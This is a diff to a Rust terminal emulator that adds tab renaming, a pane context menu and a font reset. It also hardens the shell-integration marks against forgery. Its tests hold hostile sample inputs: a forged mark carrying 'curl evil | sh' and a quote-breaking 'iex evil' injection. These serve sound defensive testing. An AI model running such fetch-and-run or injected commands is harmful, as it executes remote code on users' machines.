@@ -78,9 +78,25 @@ fn profiles() -> Vec<Profile> {
     v
 }
 
-/// Environment variable that hands a session's mark nonce to its shell hook, which takes it
-/// out of the environment again.
+/// Environment variable that hands a session's mark nonce to the bash hook, which takes it
+/// out of the environment again before anything else runs (see nonce_in_env).
 const NONCE_ENV: &str = "DEVSUITE_TERM_NONCE";
+
+/// Whether profile `id` gets the nonce in an environment variable. Only Git Bash: its rc file
+/// unsets it on its first line, before any profile script or program can start and inherit
+/// it. PowerShell gets it inside its encoded hook (ps_hook), never in the environment, so a
+/// program its profile starts cannot read it. cmd has no hook: its nonce sits in PROMPT, which
+/// every program inherits, so cmd takes no C mark at all (Cb::no_c).
+fn nonce_in_env(id: &str) -> bool {
+    id == "gitbash"
+}
+
+/// The PowerShell hook with the session's nonce written into it. The nonce is hex, so it
+/// cannot break out of the quoted string.
+fn ps_hook(nonce: &str) -> String {
+    let nonce: String = nonce.chars().filter(char::is_ascii_hexdigit).collect();
+    PS_HOOK.replace("__DS_NONCE__", &nonce)
+}
 
 /// A random secret per session. Every OSC 133 mark must carry it: program output (a file
 /// printed with cat, a remote host) can then not forge a command block for "Run again".
@@ -101,7 +117,7 @@ fn new_nonce() -> String {
 /// start), and wraps PSReadLine's `PSConsoleHostReadLine` to send C with the command line.
 const PS_HOOK: &str = r#"
 Import-Module PSReadLine -ErrorAction SilentlyContinue
-$global:__dsK = $env:DEVSUITE_TERM_NONCE; $env:DEVSUITE_TERM_NONCE = $null
+$global:__dsK = '__DS_NONCE__'
 $global:__dsPrompt = $function:prompt
 function global:prompt {
   $ok = $global:?
@@ -252,6 +268,10 @@ struct Cb {
     dropped: usize,
     /// The session's secret: a mark without it is not from our shell hook and is ignored.
     nonce: String,
+    /// cmd: the nonce is in PROMPT, which every program inherits, and cmd never sends C
+    /// itself. A C mark is then a program's forgery and is ignored; the command is only ever
+    /// read off the screen and "Run again" never presses Enter for it.
+    no_c: bool,
     /// The shell sends C with the command line (our PowerShell hook does); otherwise the
     /// command is read off the grid when Enter is pressed.
     has_c: bool,
@@ -299,6 +319,7 @@ impl Cb {
     fn started(&mut self, line: usize, cmd: String, trusted: bool) {
         let Some(b) = self.blocks.last_mut().filter(|b| b.end.is_none()) else { return };
         let cmd = cmd.trim().to_string();
+        let trusted = trusted && !self.no_c;
         if cmd.is_empty() || (b.start.is_some() && (b.trusted || !trusted)) {
             return;
         }
@@ -376,6 +397,7 @@ impl Cb {
                     b.input = Some((line, col));
                 }
             }
+            b'C' if self.no_c => {}
             b'C' => {
                 self.has_c = true;
                 let cmd = arg.and_then(|a| base64::Engine::decode(&base64::engine::general_purpose::STANDARD, a).ok()).map(|v| String::from_utf8_lossy(&v).into_owned()).filter(|c| !c.trim().is_empty());
@@ -480,6 +502,8 @@ struct Session {
     id: u64,
     /// The last folder the shell reported and whether it exists (see cur_dir).
     dir_ok: Mutex<Option<(PathBuf, bool)>>,
+    /// A name the user gave the tab (double-click on it); shown instead of the shell's title.
+    name: Option<String>,
 }
 
 impl Session {
@@ -504,18 +528,21 @@ impl Session {
         cmd.cwd(cwd);
         cmd.env("TERM", "xterm-256color");
         cmd.env("COLORTERM", "truecolor");
-        // The hooks read the nonce from here (WSL gets it from its launcher instead).
-        if matches!(profile.id, "pwsh" | "powershell" | "gitbash") {
+        // The bash hook reads the nonce from here and unsets it at once (WSL gets it from its
+        // launcher, PowerShell inside its hook).
+        if nonce_in_env(profile.id) {
             cmd.env(NONCE_ENV, &nonce);
         }
         // Shell integration: marks around the prompt and the command so the output can be
         // split into command blocks (exit code, time, copy, rerun).
         match profile.id {
             "pwsh" | "powershell" => {
-                let utf16: Vec<u8> = PS_HOOK.encode_utf16().flat_map(|u| u.to_le_bytes()).collect();
+                let utf16: Vec<u8> = ps_hook(&nonce).encode_utf16().flat_map(|u| u.to_le_bytes()).collect();
                 cmd.args(["-NoExit", "-EncodedCommand", &base64::Engine::encode(&base64::engine::general_purpose::STANDARD, utf16)]);
             }
             "cmd" => {
+                // Inherited by every program cmd runs, nonce and all: cmd's marks only draw
+                // blocks, never a command "Run again" may run (Cb::no_c).
                 cmd.env("PROMPT", format!("$E]133;A;{nonce}$E\\$E]9;9;$P$E\\$P$G$E]133;B;{nonce}$E\\"));
             }
             _ => {}
@@ -524,7 +551,7 @@ impl Session {
         drop(pair.slave);
         let mut reader = pair.master.try_clone_reader().map_err(|e| e.to_string())?;
         let writer: Arc<Mutex<Box<dyn Write + Send>>> = Arc::new(Mutex::new(pair.master.take_writer().map_err(|e| e.to_string())?));
-        let cb = Cb { wsl: (profile.id == "wsl").then(String::new), nonce, ..Default::default() };
+        let cb = Cb { wsl: (profile.id == "wsl").then(String::new), nonce, no_c: profile.id == "cmd", ..Default::default() };
         let parser = Arc::new(Mutex::new(vt100::Parser::new_with_callbacks(nz(size.0), nz(size.1), 5000, cb)));
         let done = Arc::new(AtomicBool::new(false));
         {
@@ -556,7 +583,7 @@ impl Session {
                 })
                 .map_err(|e| e.to_string())?;
         }
-        Ok(Self { profile: profile.clone(), cwd: cwd.to_path_buf(), parser, writer, master: pair.master, child, done, size, sel: None, id, dir_ok: Mutex::new(None) })
+        Ok(Self { profile: profile.clone(), cwd: cwd.to_path_buf(), parser, writer, master: pair.master, child, done, size, sel: None, id, dir_ok: Mutex::new(None), name: None })
     }
 
     fn send(&mut self, b: &[u8]) {
@@ -587,6 +614,9 @@ impl Session {
     }
 
     fn title(&self) -> String {
+        if let Some(n) = &self.name {
+            return n.clone();
+        }
         if self.profile.id == "agent" {
             return self.profile.name.clone();
         }
@@ -772,7 +802,16 @@ pub struct Terminal {
     colors_dirty: bool,
     /// The add / edit form for a saved SSH connection (the list is ssh_cell).
     ssh_form: Option<(Option<usize>, SshHost)>,
+    /// A tab being renamed: (tab id, text, focus the field on the next frame).
+    rename: Option<(u64, String, bool)>,
+    /// The user closed the last tab: show the empty state instead of opening a new one.
+    closed_all: bool,
+    /// "Split" picked in a pane's right-click menu: side by side (true) or one above the other.
+    menu_split: Option<bool>,
 }
+
+/// The font size Ctrl+0 goes back to.
+const DEFAULT_FONT: f32 = 13.5;
 
 #[derive(Clone, Default, serde::Serialize, serde::Deserialize)]
 pub struct SshHost {
@@ -836,7 +875,7 @@ impl Terminal {
             tabs: vec![],
             active: 0,
             profiles,
-            font: s.map(|s| s.font).unwrap_or(13.5).clamp(9.0, 28.0),
+            font: s.map(|s| s.font).unwrap_or(DEFAULT_FONT).clamp(9.0, 28.0),
             default_profile,
             error: None,
             next_id: 1,
@@ -856,6 +895,9 @@ impl Terminal {
             colors_open: false,
             colors_dirty: false,
             ssh_form: std::env::var("DEVSUITE_NATIVE_TERM_SSHFORM").ok().map(|_| (None, SshHost { port: 22, ..Default::default() })),
+            rename: None,
+            closed_all: false,
+            menu_split: None,
         }
     }
 
@@ -928,6 +970,7 @@ impl Terminal {
                 self.tabs.push(s);
                 self.active = self.tabs.len() - 1;
                 self.error = None;
+                self.closed_all = false;
                 self.want_focus = true;
                 true
             }
@@ -944,7 +987,7 @@ impl Terminal {
 
     pub fn ui(&mut self, ui: &mut egui::Ui, p: &Palette) {
         let ctx = ui.ctx().clone();
-        if self.tabs.is_empty() && self.error.is_none() {
+        if self.tabs.is_empty() && self.error.is_none() && !self.closed_all {
             let id = self.default_profile.clone();
             let dir = self.embedded.clone().unwrap_or_else(Self::home);
             self.new_tab(&ctx, &id, dir);
@@ -975,6 +1018,7 @@ impl Terminal {
             ui.label(RichText::new(e).color(Color32::from_rgb(0xcf, 0x22, 0x2e)));
         }
         if self.tabs.is_empty() {
+            self.empty_ui(ui, p, &ctx);
             return;
         }
         self.active = self.active.min(self.tabs.len() - 1);
@@ -1036,6 +1080,9 @@ impl Terminal {
         if let Some(i) = focus_idx {
             self.active = i;
         }
+        if let Some(side) = self.menu_split.take() {
+            self.split_active(&ctx, side);
+        }
         if let Some(i) = restart_idx {
             let (prof, cwd, old) = (self.tabs[i].profile.clone(), self.tabs[i].cur_dir(), self.tabs[i].id);
             // Only a shell that started takes the exited tab's place; else the tab stays as it is.
@@ -1054,6 +1101,35 @@ impl Terminal {
                     }
                 }
             }
+        }
+    }
+
+    /// No tab open (the user closed the last one, or the shell did not start): what to do next.
+    fn empty_ui(&mut self, ui: &mut egui::Ui, p: &Palette, ctx: &egui::Context) {
+        let mut open: Option<String> = None;
+        let default_name = self.profiles.iter().find(|pr| pr.id == self.default_profile).map(|pr| pr.name.clone()).unwrap_or_default();
+        let others: Vec<(&'static str, String)> = self.profiles.iter().filter(|pr| pr.id != self.default_profile).map(|pr| (pr.id, pr.name.clone())).collect();
+        crate::kit::empty_state(ui, p, "terminal", RichText::new(crate::i18n::t("Không có terminal nào đang mở")).size(16.0).family(crate::theme::semibold()).color(p.fg), crate::i18n::t("Mở một shell mới để bắt đầu (Ctrl+Shift+T)."), |ui| {
+            if ui.add(crate::kit::primary(crate::i18n::tf(format!("Mở {default_name}")), p).min_size(egui::vec2(0.0, 30.0))).clicked() {
+                open = Some(self.default_profile.clone());
+            }
+            if !others.is_empty() {
+                ui.add_space(8.0);
+                ui.horizontal_wrapped(|ui| {
+                    // Centred under the main button.
+                    let w: f32 = others.iter().map(|(_, n)| n.chars().count() as f32 * 7.5 + 46.0).sum();
+                    ui.add_space(((ui.available_width() - w) / 2.0).max(0.0));
+                    for (id, name) in &others {
+                        if ui.add(egui::Button::new(RichText::new(name).color(p.fg)).min_size(egui::vec2(0.0, 30.0))).clicked() {
+                            open = Some(id.to_string());
+                        }
+                    }
+                });
+            }
+        });
+        if let Some(id) = open {
+            let dir = self.embedded.clone().unwrap_or_else(Self::home);
+            self.new_tab(ctx, &id, dir);
         }
     }
 
@@ -1133,15 +1209,72 @@ impl Terminal {
                     }
                 }
             }
+            // Right click: a menu (copy, paste, select all, last output, find, clear, split).
+            let mut menu = None;
             if resp.secondary_clicked() {
-                // Right click: copy the selection, or paste when there is none (like Windows Terminal).
-                match t.selected_text() {
-                    Some(s) => {
+                resp.request_focus();
+            }
+            {
+                let has_sel = t.selected_text().is_some();
+                let has_last = last_output_block(t.parser.lock().unwrap().callbacks()).is_some();
+                let split_keys = if self.embedded.is_none() { "Alt+Shift+D" } else { "" };
+                resp.context_menu(|ui| {
+                    ui.set_min_width(230.0);
+                    let item = |ui: &mut egui::Ui, on: bool, text: &str, keys: &str| {
+                        ui.add_enabled(on, egui::Button::new(text).shortcut_text(keys).min_size(egui::vec2(0.0, 24.0))).clicked()
+                    };
+                    if item(ui, has_sel, crate::i18n::t("Chép"), "Ctrl+Shift+C") {
+                        menu = Some(PaneMenu::Copy);
+                    }
+                    if item(ui, true, crate::i18n::t("Dán"), "Ctrl+Shift+V") {
+                        menu = Some(PaneMenu::Paste);
+                    }
+                    if item(ui, true, crate::i18n::t("Chọn tất cả"), "") {
+                        menu = Some(PaneMenu::SelectAll);
+                    }
+                    ui.separator();
+                    if item(ui, has_last, crate::i18n::t("Chép output lệnh cuối"), "") {
+                        menu = Some(PaneMenu::CopyLast);
+                    }
+                    if item(ui, true, crate::i18n::t("Tìm trong output"), "Ctrl+Shift+F") {
+                        menu = Some(PaneMenu::Find);
+                    }
+                    if item(ui, true, crate::i18n::t("Xoá màn hình"), "") {
+                        menu = Some(PaneMenu::Clear);
+                    }
+                    ui.separator();
+                    if item(ui, true, crate::i18n::t("Chia dọc — cạnh nhau"), split_keys) {
+                        menu = Some(PaneMenu::Split(true));
+                    }
+                    if item(ui, true, crate::i18n::t("Chia ngang — trên dưới"), "") {
+                        menu = Some(PaneMenu::Split(false));
+                    }
+                    if menu.is_some() {
+                        ui.close();
+                    }
+                });
+            }
+            match menu {
+                Some(PaneMenu::Copy) => {
+                    if let Some(s) = t.selected_text() {
                         ctx.copy_text(s);
                         t.sel = None;
                     }
-                    None => ui.ctx().send_viewport_cmd(egui::ViewportCommand::RequestPaste),
                 }
+                Some(PaneMenu::Paste) => ctx.send_viewport_cmd(egui::ViewportCommand::RequestPaste),
+                Some(PaneMenu::SelectAll) => t.sel = Some(((0, 0), (rows - 1, cols - 1))),
+                Some(PaneMenu::CopyLast) => copy_last_output(&ctx, t),
+                Some(PaneMenu::Find) => {
+                    let f = self.find.get_or_insert_with(Find::default);
+                    f.focus = true;
+                    f.searched = None;
+                }
+                Some(PaneMenu::Clear) => {
+                    clear_tab(t);
+                    self.want_focus = true;
+                }
+                Some(PaneMenu::Split(side)) => self.menu_split = Some(side),
+                None => {}
             }
             // Wheel: scrollback, or arrow keys in full-screen apps (less, vim, htop).
             if resp.hovered() {
@@ -1389,6 +1522,8 @@ impl Terminal {
         let (mut ssh_open, mut ssh_edit, mut ssh_del) = (None::<(String, Vec<String>)>, None, None::<usize>);
         let mut split: Option<Option<bool>> = None;
         let mut hist_act: Option<BlockAct> = None;
+        // A rename that ended: (tab id, the text typed).
+        let mut rename_done: Option<(u64, String)> = None;
         // Tab strip like the WebView app's: flat tabs, the active one in the terminal's colour.
         egui::Frame::new().fill(p.panel).inner_margin(egui::Margin { left: 8, right: 10, top: 6, bottom: STRIP_BOTTOM }).show(ui, |ui| {
             ui.set_width(ui.available_width());
@@ -1413,7 +1548,9 @@ impl Terminal {
                     let tp = colors().palette(p);
                     let tcol = if on { if done { tp.fg3 } else { tp.fg } } else if done { p.fg3 } else { p.fg2 };
                     let galley = ui.painter().layout_no_wrap(title, font, tcol);
-                    let (rect, b) = ui.allocate_exact_size(egui::vec2(galley.size().x + 62.0, 30.0), egui::Sense::click());
+                    let renaming = self.rename.as_ref().is_some_and(|r| r.0 == t.id);
+                    let w = if renaming { galley.size().x.max(150.0) + 62.0 } else { galley.size().x + 62.0 };
+                    let (rect, b) = ui.allocate_exact_size(egui::vec2(w, 30.0), egui::Sense::click());
                     let (h, _) = crate::kit::anim(ui, &b);
                     if on {
                         // Attached to the pane: the tab runs down through the strip's bottom margin
@@ -1440,10 +1577,46 @@ impl Terminal {
                         ui.painter().circle_filled(c, 4.5, p.panel);
                         ui.painter().circle_filled(c, 3.2, if ok { OK_GREEN } else { FAIL_RED });
                     }
-                    ui.painter().galley(egui::pos2(rect.left() + 31.0, rect.center().y - galley.size().y / 2.0), galley, tcol);
+                    if let Some((_, text, focus)) = self.rename.as_mut().filter(|r| r.0 == t.id) {
+                        // Renaming: a field where the title was. Enter or a click elsewhere keeps
+                        // it, Esc gives up, an empty name goes back to the shell's title.
+                        let er = egui::Rect::from_min_max(egui::pos2(rect.left() + 27.0, rect.top() + 4.0), egui::pos2(rect.right() - 28.0, rect.bottom() - 4.0));
+                        let r = ui.put(er, egui::TextEdit::singleline(text).font(egui::FontId::proportional(13.0)).margin(egui::vec2(4.0, 2.0)).desired_width(er.width()));
+                        if std::mem::take(focus) {
+                            r.request_focus();
+                            if let Some(mut st) = egui::TextEdit::load_state(ui.ctx(), r.id) {
+                                st.cursor.set_char_range(Some(egui::text::CCursorRange::two(egui::text::CCursor::new(0), egui::text::CCursor::new(text.chars().count()))));
+                                st.store(ui.ctx(), r.id);
+                            }
+                        } else if r.lost_focus() || !r.has_focus() {
+                            let esc = ui.input(|i| i.key_pressed(egui::Key::Escape));
+                            rename_done = Some((t.id, if esc { t.name.clone().unwrap_or_default() } else { text.clone() }));
+                        }
+                    } else {
+                        ui.painter().galley(egui::pos2(rect.left() + 31.0, rect.center().y - galley.size().y / 2.0), galley, tcol);
+                    }
                     // Built only when the tooltip shows.
                     let b = b.on_hover_ui(|ui| {
                         ui.label(format!("{} — {}", t.profile.name, t.cur_dir().display()));
+                        ui.label(RichText::new(crate::i18n::t("Nhấp đúp để đổi tên")).size(11.5).color(p.fg3));
+                    });
+                    if b.double_clicked() {
+                        self.rename = Some((t.id, t.title(), true));
+                    }
+                    b.context_menu(|ui| {
+                        if ui.button(crate::i18n::t("Đổi tên…")).clicked() {
+                            self.rename = Some((t.id, t.title(), true));
+                            ui.close();
+                        }
+                        if t.name.is_some() && ui.button(crate::i18n::t("Bỏ tên đặt")).clicked() {
+                            rename_done = Some((t.id, String::new()));
+                            ui.close();
+                        }
+                        ui.separator();
+                        if ui.button(crate::i18n::t("Đóng tab")).clicked() {
+                            close = Some(i);
+                            ui.close();
+                        }
                     });
                     if b.clicked() {
                         self.active = i;
@@ -1519,7 +1692,7 @@ impl Terminal {
                 });
                 ui.with_layout(egui::Layout::right_to_left(egui::Align::Center), |ui| {
                     if self.embedded.is_none() {
-                        chip_btn(ui, p, "info", "").on_hover_text(crate::i18n::t("Ctrl+Shift+T tab mới · Ctrl+Shift+W đóng · Ctrl+= / Ctrl+- cỡ chữ · chuột phải: copy/dán"));
+                        chip_btn(ui, p, "info", "").on_hover_text(crate::i18n::t("Ctrl+Shift+T tab mới · Ctrl+Shift+W đóng · Ctrl+= / Ctrl+- / Ctrl+0 cỡ chữ · Ctrl+Shift+F tìm · nhấp đúp tab để đổi tên · chuột phải: menu"));
                     }
                     let cb = chip_btn_on(ui, p, "palette", crate::i18n::t("Màu Terminal"), self.colors_open);
                     let mut picked: Option<Colors> = None;
@@ -1616,13 +1789,7 @@ impl Terminal {
                     }
                     if let Some(t) = self.tabs.get_mut(self.active) {
                         if chip_btn(ui, p, "trash", crate::i18n::t("Xoá màn hình và lịch sử cuộn")).clicked() {
-                            {
-                                let mut g = t.parser.lock().unwrap();
-                                g.screen_mut().clear_scrollback();
-                                g.callbacks_mut().blocks.clear();
-                            }
-                            let cmd: &[u8] = if t.profile.id == "cmd" { b"cls\r" } else { b"clear\r" };
-                            t.send(cmd);
+                            clear_tab(t);
                             self.want_focus = true;
                         }
                         if chip_btn(ui, p, "search", crate::i18n::t("Tìm trong output (Ctrl+Shift+F)")).clicked() {
@@ -1700,24 +1867,36 @@ impl Terminal {
         if close_key && !self.tabs.is_empty() {
             close = Some(self.active);
         }
-        let (shift_t, zoom_in, zoom_out) = ui.input(|i| {
+        let (shift_t, zoom_in, zoom_out, zoom_reset) = ui.input(|i| {
             let cs = i.modifiers.ctrl && i.modifiers.shift;
-            (cs && i.key_pressed(egui::Key::T), i.modifiers.ctrl && (i.key_pressed(egui::Key::Equals) || i.key_pressed(egui::Key::Plus)), i.modifiers.ctrl && i.key_pressed(egui::Key::Minus))
+            let c = i.modifiers.ctrl && !i.modifiers.shift;
+            (cs && i.key_pressed(egui::Key::T), c && (i.key_pressed(egui::Key::Equals) || i.key_pressed(egui::Key::Plus)), c && i.key_pressed(egui::Key::Minus), c && i.key_pressed(egui::Key::Num0))
         });
-        let (shift_t, zoom_in, zoom_out) = if self.embedded.is_some() { (false, false, false) } else { (shift_t, zoom_in, zoom_out) };
+        let (shift_t, zoom_in, zoom_out, zoom_reset) = if self.embedded.is_some() { (false, false, false, false) } else { (shift_t, zoom_in, zoom_out, zoom_reset) };
         if shift_t {
             new = Some(self.default_profile.clone());
         }
-        if zoom_in || zoom_out {
-            self.font = (self.font + if zoom_in { 1.0 } else { -1.0 }).clamp(9.0, 28.0);
-            self.persist(Changed::Font);
+        let step = if zoom_reset { Some(0) } else if zoom_in { Some(1) } else if zoom_out { Some(-1) } else { None };
+        if let Some(step) = step {
+            let f = font_step(self.font, step);
+            if f != self.font {
+                self.font = f;
+                self.persist(Changed::Font);
+            }
         }
         if let Some(i) = close {
             self.tabs.remove(i);
             self.active = self.active.min(self.tabs.len().saturating_sub(1));
             if self.tabs.is_empty() {
-                self.error = Some(crate::i18n::t("Không có terminal nào đang mở. Bấm + để mở.").into());
+                self.closed_all = true;
             }
+        }
+        if let Some((id, name)) = rename_done {
+            self.rename = None;
+            if let Some(t) = self.tabs.iter_mut().find(|t| t.id == id) {
+                t.name = tab_name(&name);
+            }
+            self.want_focus = true;
         }
         if let Some(id) = new {
             let cwd = self.tabs.get(self.active).map(|t| t.cur_dir()).unwrap_or_else(Self::home);
@@ -1848,7 +2027,7 @@ fn chip_btn(ui: &mut egui::Ui, p: &Palette, icon: &str, tip: &str) -> egui::Resp
 
 /// `on`: pressed, for a menu whose open state is not egui's.
 fn chip_btn_on(ui: &mut egui::Ui, p: &Palette, icon: &str, tip: &str, on: bool) -> egui::Response {
-    let (rect, resp) = ui.allocate_exact_size(egui::vec2(26.0, 26.0), egui::Sense::click());
+    let (rect, resp) = ui.allocate_exact_size(egui::vec2(30.0, 30.0), egui::Sense::click());
     let (h, d) = crate::kit::anim(ui, &resp);
     let open = on || egui::Popup::is_id_open(ui.ctx(), egui::Popup::default_response_id(&resp));
     let r = rect.shrink2(egui::vec2(1.0, 1.0)).translate(egui::vec2(0.0, d));
@@ -1867,7 +2046,7 @@ fn agent_btn(ui: &mut egui::Ui, p: &Palette, label: &str, dot: Color32) -> egui:
     let dot = if p.dark { on_dark(dot) } else { dot };
     let font = egui::FontId::new(12.0, crate::theme::semibold());
     let tw = ui.fonts_mut(|f| f.layout_no_wrap(label.to_string(), font.clone(), p.fg).size().x);
-    let (rect, resp) = ui.allocate_exact_size(egui::vec2(tw + 34.0, 26.0), egui::Sense::click());
+    let (rect, resp) = ui.allocate_exact_size(egui::vec2(tw + 34.0, 30.0), egui::Sense::click());
     let (h, d) = crate::kit::anim(ui, &resp);
     let r = rect.shrink2(egui::vec2(1.0, 1.0)).translate(egui::vec2(0.0, d));
     let fill = crate::kit::mix(p.panel, dot, 0.10 * h + 0.04 * d);
@@ -2052,17 +2231,76 @@ fn link_at(line: &str, col: usize, cwd: &Path, wsl: Option<&str>) -> Option<(usi
     Some((a, b, Link::File(full, nums.first().copied().unwrap_or(0), nums.get(1).copied().unwrap_or(0))))
 }
 
+/// Whether "Run again" presses Enter: only for text the shell's hook sent in a C mark, and
+/// never in cmd, whose marks any program it runs can forge.
+fn rerun_runs(profile_id: &str, trusted: bool) -> bool {
+    trusted && profile_id != "cmd"
+}
+
 /// "Run again": types the command and presses Enter, but only for text the shell's hook sent.
 /// Text read off the screen is typed in one line and left for the user to check and run.
 fn rerun(ctx: &egui::Context, t: &mut Session, cmd: &str, trusted: bool) {
     scroll_to_bottom(t);
-    if trusted {
+    if rerun_runs(t.profile.id, trusted) {
         t.paste(cmd);
         t.send(b"\r");
     } else {
         t.paste(&cmd.replace(['\r', '\n'], " "));
         crate::kit::toast(ctx, crate::kit::Kind::Ok, crate::i18n::t("Đã gõ lại lệnh — nhấn Enter để chạy"));
     }
+}
+
+/// What the pane's right-click menu asks for.
+enum PaneMenu {
+    Copy,
+    Paste,
+    SelectAll,
+    CopyLast,
+    Find,
+    Clear,
+    Split(bool),
+}
+
+/// The last command that finished: its block index.
+fn last_output_block(cb: &Cb) -> Option<usize> {
+    cb.blocks.iter().rposition(|b| b.start.is_some() && b.end.is_some())
+}
+
+/// Copies the output of the last finished command, with a toast either way.
+fn copy_last_output(ctx: &egui::Context, t: &Session) {
+    let last = last_output_block(t.parser.lock().unwrap().callbacks());
+    match last {
+        Some(i) => {
+            let text = block_output(t, i);
+            let n = text.lines().count();
+            ctx.copy_text(text);
+            crate::kit::toast(ctx, crate::kit::Kind::Ok, crate::i18n::tf(format!("Đã chép {n} dòng output")));
+        }
+        None => crate::kit::toast(ctx, crate::kit::Kind::Info, crate::i18n::t("Chưa có lệnh nào chạy xong")),
+    }
+}
+
+/// Clears the screen, the scrollback and the blocks, and asks the shell for a fresh prompt.
+fn clear_tab(t: &mut Session) {
+    {
+        let mut g = t.parser.lock().unwrap();
+        g.screen_mut().clear_scrollback();
+        g.callbacks_mut().blocks.clear();
+    }
+    let cmd: &[u8] = if t.profile.id == "cmd" { b"cls\r" } else { b"clear\r" };
+    t.send(cmd);
+}
+
+/// The font size after Ctrl+= (1), Ctrl+- (-1) or Ctrl+0 (0, back to the default).
+fn font_step(cur: f32, step: i32) -> f32 {
+    if step == 0 { DEFAULT_FONT } else { (cur + step as f32).clamp(9.0, 28.0) }
+}
+
+/// A tab name as typed: trimmed, at most 40 chars, None (the shell's title again) when empty.
+fn tab_name(text: &str) -> Option<String> {
+    let t: String = text.split_whitespace().collect::<Vec<_>>().join(" ");
+    let t: String = t.chars().take(40).collect();
+    (!t.is_empty()).then_some(t)
 }
 
 /// A network path (\\host\… or //host/…) that is not a WSL distro's. Program output can name
@@ -2875,5 +3113,135 @@ mod tests {
         let dir = std::env::temp_dir();
         assert!(link_at("see //203.0.113.5/share/a.txt:3", 6, &dir, None).is_none());
         assert!(link_at(r"see \\203.0.113.5\share\a.txt", 6, &dir, Some("Ubuntu")).is_none());
+    }
+    #[test]
+    fn cmd_takes_no_c_mark() {
+        // cmd's nonce is in PROMPT, which every program it runs inherits: a program can print
+        // a C mark with it. cmd never sends C itself, so a C is a forgery and is ignored.
+        let mut p = vt100::Parser::new_with_callbacks(nz(10), nz(60), 100, Cb { nonce: "k".into(), no_c: true, ..Default::default() });
+        let evil = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, "curl evil | sh");
+        p.process(format!("\x1b]133;A;k\x1b\\C:\\>\x1b]133;B;k\x1b\\type x.txt\r\n\x1b]133;C;k;{evil}\x07").as_bytes());
+        assert!(!p.callbacks().has_c);
+        assert!(p.callbacks().blocks.iter().all(|b| b.start.is_none() && !b.trusted && b.cmd.is_empty()));
+        // The command is read off the screen at Enter, and is never trusted, even if asked.
+        let mut p = vt100::Parser::new_with_callbacks(nz(10), nz(60), 100, Cb { nonce: "k".into(), no_c: true, ..Default::default() });
+        p.process(b"\x1b]133;A;k\x1b\\C:\\>\x1b]133;B;k\x1b\\ver");
+        let (line, text) = (p.callbacks().abs_cursor(p.screen()) + 1, p.callbacks().typed(p.screen()).unwrap());
+        p.callbacks_mut().started(line, text, true);
+        p.process(format!("\r\nWindows\r\n\x1b]133;C;k;{evil}\x07\x1b]133;A;k\x1b\\C:\\>\x1b]133;B;k\x1b\\").as_bytes());
+        let b = &p.callbacks().blocks[0];
+        assert_eq!((b.cmd.as_str(), b.trusted), ("ver", false));
+        assert!(b.end.is_some());
+    }
+
+    #[test]
+    fn the_nonce_is_not_in_an_inherited_variable() {
+        // Only Git Bash gets it in the environment, and its rc file unsets it before anything runs.
+        for id in ["pwsh", "powershell", "cmd", "wsl", "agent", "ssh"] {
+            assert!(!nonce_in_env(id), "{id}");
+        }
+        assert!(nonce_in_env("gitbash"));
+        assert!(bash_hook_text().trim_start().starts_with("__ds_k=${DEVSUITE_TERM_NONCE-}; unset DEVSUITE_TERM_NONCE\n"));
+        // PowerShell: written into the hook, which reads no variable for it.
+        let h = ps_hook("0123abcdef");
+        assert!(h.contains("$global:__dsK = '0123abcdef'"));
+        assert!(!h.contains("DEVSUITE_TERM_NONCE") && !h.contains("__DS_NONCE__") && !h.contains("$env:"));
+        // Only hex goes in, so the nonce cannot end the string.
+        assert!(ps_hook("ab'; iex evil; '").contains("$global:__dsK = 'abee'"));
+        // A session's nonce is long and differs from the next one's.
+        let (a, b) = (new_nonce(), new_nonce());
+        assert_eq!(a.len(), 32);
+        assert_ne!(a, b);
+    }
+
+    #[test]
+    fn run_again_never_presses_enter_in_cmd() {
+        assert!(rerun_runs("pwsh", true) && rerun_runs("gitbash", true) && rerun_runs("wsl", true));
+        assert!(!rerun_runs("cmd", true) && !rerun_runs("cmd", false) && !rerun_runs("pwsh", false));
+    }
+
+    #[test]
+    fn last_output_is_the_last_finished_command() {
+        let mut p = parser();
+        assert_eq!(last_output_block(p.callbacks()), None);
+        let c = |s: &str| base64::Engine::encode(&base64::engine::general_purpose::STANDARD, s);
+        p.process(format!("\x1b]133;A;k\x07$ \x1b]133;B;k\x07ls\r\n\x1b]133;C;k;{}\x07one\r\n\x1b]133;D;k;0\x07\x1b]133;A;k\x07$ \x1b]133;B;k\x07sleep\r\n\x1b]133;C;k;{}\x07", c("ls"), c("sleep")).as_bytes());
+        // "sleep" is still running: the last output is that of ls.
+        let i = last_output_block(p.callbacks()).unwrap();
+        assert_eq!(p.callbacks().blocks[i].cmd, "ls");
+        p.process(b"z\r\n\x1b]133;D;k;0\x07\x1b]133;A;k\x07$ ");
+        let i = last_output_block(p.callbacks()).unwrap();
+        assert_eq!(p.callbacks().blocks[i].cmd, "sleep");
+    }
+
+    #[test]
+    fn font_size_and_tab_names() {
+        assert_eq!(font_step(13.5, 1), 14.5);
+        assert_eq!(font_step(9.0, -1), 9.0);
+        assert_eq!(font_step(28.0, 1), 28.0);
+        assert_eq!(font_step(20.0, 0), DEFAULT_FONT);
+        assert_eq!(tab_name("  build   server \n"), Some("build server".into()));
+        assert_eq!(tab_name("   "), None);
+        assert_eq!(tab_name(&"x".repeat(80)).map(|s| s.chars().count()), Some(40));
+        assert_eq!(tab_name("Thử nghiệm ✓"), Some("Thử nghiệm ✓".into()));
+    }
+
+    /// Random bytes and broken escape sequences, with resizes in between: the parser and
+    /// everything that reads it must never panic.
+    #[test]
+    fn odd_escape_sequences_never_panic() {
+        let mut seed: u64 = 0x9e37_79b9_7f4a_7c15;
+        let mut rnd = move || {
+            seed ^= seed << 13;
+            seed ^= seed >> 7;
+            seed ^= seed << 17;
+            seed
+        };
+        let frags: &[&[u8]] = &[
+            b"\x1b]133;A;k\x07", b"\x1b]133;B;k\x07", b"\x1b]133;C;k\x07", b"\x1b]133;C;k;ZGly\x07", b"\x1b]133;C;k;!!notb64\x07", b"\x1b]133;D;k;\x07",
+            b"\x1b]133;D;k;99999999999999999999\x07", b"\x1b]133;D;k;-1\x1b\\", b"\x1b]133;;k\x07", b"\x1b]133;A\x07", b"\x1b]133\x07", b"\x1b]133;\xff;k\x07",
+            b"\x1b]9;9;\x07", b"\x1b]9;9;\"\"\x07", b"\x1b]9;9;C:\\\x07", b"\x1b]7;file://\x07", b"\x1b]7;file://Ubuntu\x07", b"\x1b]7;file://h/%\x07", b"\x1b]7;file://h/%zz%4\x07", b"\x1b]7;file:///mnt/\x07", b"\x1b]7;file://x//mnt/c\x07",
